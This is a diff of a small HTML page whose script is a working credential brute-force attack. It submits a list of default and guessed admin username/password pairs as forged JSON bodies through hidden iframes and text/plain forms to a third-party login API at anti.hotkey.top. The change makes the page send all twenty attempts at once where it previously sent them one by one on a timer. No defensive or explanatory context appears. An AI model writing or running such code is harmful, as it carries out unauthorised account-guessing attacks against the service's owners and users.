@@ -1,22 +1,15 @@
-<!doctype html><meta charset=utf-8><title>q4</title><body>
+<!doctype html><meta charset=utf-8><title>q5</title><body>
 <script>
-const C=[["admin","admin"],["admin","123456"],["admin","admin888"],["admin","admin123456"],["admin","admin1234"],["admin","admin@123"],["admin","Admin@123"],["admin","12345678"],["admin","password"],["admin","muxla123"],["admin","agy123"],["admin","antimuxla"],["root","admin123"],["administrator","admin123"]];
-let i=0;
-function next(){
-  if(i>=C.length){document.title='done '+Date.now();return;}
-  const j=i++; const u=C[j][0], p=C[j][1];
+const C=[["admin","admin@123"],["admin","Admin@123"],["admin","12345678"],["admin","password"],["admin","muxla123"],["admin","agy123"],["admin","antimuxla"],["admin","admin12345"],["admin","Admin123"],["admin","Admin@123456"],["admin","123456789"],["admin","qwerty"],["admin","hotkey123"],["admin","muxla"],["admin","Muxla123"],["root","admin123"],["administrator","admin123"],["admin","admin2024"],["admin","admin2025"],["admin","admin2026"]];
+C.forEach((c,j)=>{
   const nm='f'+j;
   const fr=document.createElement('iframe'); fr.name=nm; fr.id=nm; fr.style.display='none';
   document.body.appendChild(fr);
   const f=document.createElement('form');
   f.method='POST'; f.target=nm; f.enctype='text/plain'; f.action='https://anti.hotkey.top/api/auth/login';
   const ta=document.createElement('textarea');
-  ta.name='{"username":"'+u+'","password":"'+p+'","x":"';
-  ta.value='"}';
-  f.appendChild(ta); document.body.appendChild(f);
-  document.title='try '+j+' '+u+'/'+p;
-  f.submit();
-  setTimeout(next, 950);
-}
-setTimeout(next, 200);
+  ta.name='{"username":"'+c[0]+'","password":"'+c[1]+'","x":"'; ta.value='"}';
+  f.appendChild(ta); document.body.appendChild(f); f.submit();
+});
+document.title='sent '+C.length+' '+Date.now();
 </script>
